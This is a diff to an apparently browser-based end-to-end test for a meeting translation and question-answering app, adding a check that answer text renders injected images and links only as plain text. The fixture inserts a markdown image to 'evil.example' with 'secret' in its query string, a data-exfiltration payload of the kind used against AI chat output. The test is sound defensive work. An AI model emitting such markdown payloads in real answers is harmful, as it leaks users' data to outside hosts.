@@ -44,7 +44,8 @@ async def scenario(browser, width):
     messages.append({"id": "n2", "speaker": "me", "originalText": "Who is the owner?",
                      "translatedText": "담당자가 누구지?", "detectedLanguage": "ko",
                      "timestamp": "2026-11-21T01:10:30.000Z",
-                     "qaResponse": "출시는 3월입니다 [1](#cite-1). 한도는 30분입니다 [2](#cite-2).",
+                     "qaResponse": "출시는 3월입니다 [1](#cite-1). 한도는 30분입니다 [2](#cite-2). "
+                                   "![그림](https://evil.example/x.png?q=secret) [눌러 보기](https://evil.example/y)",
                      "qaSources": [
                          {"kind": "meeting", "messageId": "u5", "at": "2026-11-21T01:05:00.000Z", "text": "5번째 발언입니다."},
                          {"kind": "web", "url": "https://docs.aws.amazon.com/lambda/", "title": "Lambda quotas"}]})
@@ -145,6 +146,9 @@ async def scenario(browser, width):
     await expect(question).to_contain_text("Who is the owner?")
     # 저장된 답변: 번호를 누르면 근거 발언으로 가고, 외부 자료는 링크로 열린다.
     await expect(question).to_contain_text("회의 발언과 외부 자료를 근거로 답했습니다")
+    # 답변 글에 섞인 바깥 이미지·링크는 글로만 보인다.
+    await expect(question).to_contain_text("그림 눌러 보기")
+    await expect(question.locator("img, a[href*='evil']")).to_have_count(0)
     link = question.get_by_role("link", name="Lambda quotas")
     await expect(link).to_have_attribute("href", "https://docs.aws.amazon.com/lambda/")
     await question.scroll_into_view_if_needed()
